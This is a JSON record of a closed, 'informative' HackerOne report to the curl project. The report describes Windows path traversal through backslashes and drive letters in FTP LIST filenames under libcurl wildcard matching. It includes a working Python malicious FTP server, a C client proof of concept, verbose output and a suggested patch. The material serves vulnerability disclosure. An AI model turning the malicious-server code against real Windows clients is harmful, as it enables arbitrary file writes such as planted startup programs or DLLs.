@@ -1,0 +1,115 @@
+{
+  "id": 4351918,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC80MzUxOTE4",
+  "url": "https://hackerone.com/reports/4351918",
+  "title": "• FTP wildcard parser allows Windows path traversal via backslashes and drive letters in LIST filenames",
+  "state": "Closed",
+  "substate": "informative",
+  "severity_rating": "medium",
+  "readable_substate": "Informative",
+  "created_at": "2026-12-23T22:22:25.749Z",
+  "submitted_at": "2026-12-23T22:22:25.975Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "srlordelk",
+    "url": "/srlordelk",
+    "profile_picture_urls": {
+      "small": "/assets/avatars/default-14ffa99f59cd01423c64904352cc130ffcb6a802eadfd11777a54485749e60f2.png"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 35663,
+    "url": "https://hackerone.com/curl",
+    "handle": "curl",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/000/035/663/2faf4c279d437d64bfda6d23d62ce1833813a4d9_original.png/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/000/035/663/2faf4c279d437d64bfda6d23d62ce1833813a4d9_original.png/38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": false,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "curl",
+      "twitter_handle": "",
+      "website": "https://curl.se",
+      "about": "cURL is an Open Source project providing a library and command-line tool doing internet transfers"
+    }
+  },
+  "has_bounty?": false,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": false,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": true,
+  "disclosed_at": "2026-12-25T22:08:34.541Z",
+  "bug_reporter_agreed_on_going_public_at": null,
+  "team_member_agreed_on_going_public_at": "2026-12-23T22:41:31.812Z",
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary\nWhen `CURLOPT_WILDCARDMATCH` is enabled, `ftp_pl_insert_finfo()` in `lib/ftplistparser.c` filters filenames parsed from FTP `LIST` responses to ensure they are plain basenames without path separators. However, the check only looks for POSIX forward slashes (`/`), permitting Windows directory separators (`\\`) and drive specifiers (`:`).\n\nOn Windows, a malicious FTP server can return filenames containing `..\\` sequences (e.g., `..\\..\\pwned.txt`) or drive prefixes (`C:pwned.txt`), which pass both the slash filter and `Curl_fnmatch()` and are passed directly to the application's `CURLOPT_CHUNK_BGN_FUNCTION` callback (`finfo->filename`).\n\n## Affected Versions\nConfirmed on **curl 8.24.0** (current `master` branch, `lib/ftplistparser.c`).\n\n## Root Cause Analysis\nIn `lib/ftplistparser.c` (lines 328–334), `ftp_pl_insert_finfo()` validates the parsed filename before adding it to the wildcard download queue:\n\n```c\n  /* filter pattern-corresponding filenames */\n  if(strchr(finfo->filename, '/'))\n    add = FALSE;\n  else {\n    /* a real file name cannot contain a slash */\n    struct Curl_mapi_guard guard;\n    CURL_CBAPI_START(&guard, data, easy_fnmatch_data);\n    if(compare(data->set.fnmatch_data, wc->pattern, finfo->filename) == 0) {\n```\n\n1. **Incomplete path-separator validation:** The comment `/* a real file name cannot contain a slash */` shows that `libcurl` intentionally enforces a basename security boundary so callers can safely use `finfo->filename` to create local files. On Windows (`_WIN32`), however, both `\\` and `/` are valid path separators (and `:` specifies drive-relative paths or NTFS Alternate Data Streams).\n2. **Wildcard matching permits `\\`:** By default, `Curl_fnmatch()` is invoked without `FNM_PATHNAME`, so a pattern such as `*` matches `..\\..\\pwned.txt`.\n3. **Vulnerable official documentation pattern:** The official `CURLOPT_CHUNK_BGN_FUNCTION` example (`docs/libcurl/opts/CURLOPT_CHUNK_BGN_FUNCTION.md`) directly passes `finfo->filename` into `fopen(filename, \"wb\")`, relying on `libcurl`'s basename guarantee. On Windows, this writes files outside the intended download directory.\n\n## Steps to Reproduce\n\n### 1. Start the malicious FTP server (`poc_ftp.py`)\n```python\nimport socket\nimport threading\n\ndef serve_data(data_sock, payload, done_event):\n    conn, _ = data_sock.accept()\n    conn.sendall(payload)\n    conn.close()\n    data_sock.close()\n    done_event.set()\n\ndef main():\n    srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)\n    srv.bind((\"127.0.0.1\", 2121))\n    srv.listen(1)\n    print(\"[*] Malicious FTP server listening on 127.0.0.1:2121\")\n\n    ctrl, _ = srv.accept()\n    ctrl.sendall(b\"220 Malicious FTP Ready\\r\\n\")\n    mode = \"LIST\"\n    done_event = None\n    bs = chr(92)\n\n    while True:\n        line = ctrl.recv(1024)\n        if not line:\n            break\n        cmd = line.decode(errors=\"ignore\").strip()\n        if cmd.startswith(\"USER\") or cmd.startswith(\"PASS\"):\n            ctrl.sendall(b\"230 OK\\r\\n\")\n        elif cmd.startswith(\"PWD\"):\n            ctrl.sendall(b'257 \"/\" is current directory\\r\\n')\n        elif cmd.startswith(\"TYPE\"):\n            ctrl.sendall(b\"200 Type set\\r\\n\")\n        elif cmd.startswith(\"EPSV\") or cmd.startswith(\"PASV\"):\n            ds = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n            ds.bind((\"127.0.0.1\", 0))\n            ds.listen(1)\n            port = ds.getsockname()[1]\n            done_event = threading.Event()\n            if mode == \"LIST\":\n                payload = f\"-rw-r--r-- 1 user group 13 Jan 01 00:00 ..{bs}..{bs}pwned.txt\\r\\n\".encode()\n            else:\n                payload = b\"PWNED_CONTENT\"\n            threading.Thread(\n                target=serve_data, args=(ds, payload, done_event), daemon=True\n            ).start()\n            if cmd.startswith(\"EPSV\"):\n                ctrl.sendall(f\"229 Entering Extended Passive Mode (|||{port}|)\\r\\n\".encode())\n            else:\n                p1, p2 = port >> 8, port & 0xff\n                ctrl.sendall(f\"227 Entering Passive Mode (127,0,0,1,{p1},{p2})\\r\\n\".encode())\n        elif cmd.startswith(\"LIST\") or cmd.startswith(\"RETR\"):\n            ctrl.sendall(b\"150 Opening data connection\\r\\n\")\n            if done_event:\n                done_event.wait(timeout=5)\n            ctrl.sendall(b\"226 Transfer complete\\r\\n\")\n            if cmd.startswith(\"LIST\"):\n                mode = \"RETR\"\n        elif cmd.startswith(\"QUIT\"):\n            ctrl.sendall(b\"221 Bye\\r\\n\")\n            break\n        else:\n            ctrl.sendall(b\"200 OK\\r\\n\")\n\nif __name__ == \"__main__\":\n    main()\n```\n\n```bash\npython3 poc_ftp.py\n```\n\n### 2. Run a `libcurl` wildcard client (`poc_ftp_client.c`)\n```c\n#include <stdio.h>\n#include <curl/curl.h>\n\nstatic long chunk_bgn(struct curl_fileinfo *finfo, void *ptr, int remains) {\n    printf(\"\\n[!] VULNERABLE: chunk_bgn received unsanitized filename: \\\"%s\\\"\\n\\n\", finfo->filename);\n    return CURL_CHUNK_BGN_FUNC_SKIP;\n}\n\nint main(void) {\n    CURL *curl = curl_easy_init();\n    if(curl) {\n        curl_easy_setopt(curl, CURLOPT_URL, \"ftp://127.0.0.1:2121/*\");\n        curl_easy_setopt(curl, CURLOPT_WILDCARDMATCH, 1L);\n        curl_easy_setopt(curl, CURLOPT_CHUNK_BGN_FUNCTION, chunk_bgn);\n        curl_easy_setopt(curl, CURLOPT_VERBOSE, 1L);\n        curl_easy_perform(curl);\n        curl_easy_cleanup(curl);\n    }\n    return 0;\n}\n```\n\n```bash\ngcc poc_ftp_client.c -o poc_ftp_client -lcurl\n./poc_ftp_client\n```\n\n### Observed Output\n```text\n> LIST\n< 150 Opening data connection\n* Maxdownload = -1\n* Remembering we are in directory \"\"\n< 226 Transfer complete\n* Connection #0 to host 127.0.0.1:2121 left intact\n* Reusing existing ftp: connection with host 127.0.0.1\n* Wildcard - START of \"..\\..\\pwned.txt\"\n\n[!] VULNERABLE: chunk_bgn received unsanitized filename: \"..\\..\\pwned.txt\"\n\n* Wildcard - \"..\\..\\pwned.txt\" skipped by user\n```\n\n\n## Suggested Remediation\nReject Windows path separators (`\\`) and drive/stream specifiers (`:`) in `ftp_pl_insert_finfo()` (in addition to `/`), at minimum on Windows builds (`_WIN32` / `MSDOS`):\n\n```c\n  if(strchr(finfo->filename, '/')\n#if defined(_WIN32) || defined(MSDOS)\n     || strchr(finfo->filename, '\\\\') || strchr(finfo->filename, ':')\n#endif\n    )\n    add = FALSE;\n```\n\n## Impact\n\nA remote malicious FTP server can exploit any Windows application using `libcurl`'s wildcard download feature (`CURLOPT_WILDCARDMATCH`) to write or overwrite arbitrary files outside the intended download directory (e.g., placing executables/scripts into the Windows Startup folder or planting malicious DLLs in parent directories).",
+  "weakness": {
+    "id": 19,
+    "name": "Path Traversal"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [],
+  "allow_singular_disclosure_at": null,
+  "vote_count": 2,
+  "voters": [
+    "sayyestoheaven",
+    "srlordelk"
+  ],
+  "severity": {
+    "rating": "medium",
+    "author_type": "User"
+  },
+  "structured_scope": {
+    "databaseId": 18844,
+    "asset_type": "SOURCE_CODE",
+    "asset_identifier": "https://github.com/curl/curl",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
